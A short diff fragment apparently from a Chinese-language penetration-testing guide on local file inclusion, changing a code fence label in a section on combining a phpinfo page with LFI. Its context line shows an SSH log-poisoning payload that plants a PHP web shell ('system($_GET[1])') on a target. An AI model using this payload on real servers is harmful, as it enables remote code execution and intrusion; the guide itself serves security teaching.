@@ -263,7 +263,7 @@ ssh '<?php system($_GET[1]);?>'@target.com
 
 ### 5.2 PHPInfo + LFI → 临时文件包含
 
-```
+```text
 条件:
 1. 存在 phpinfo() 页面
 2. 存在 LFI
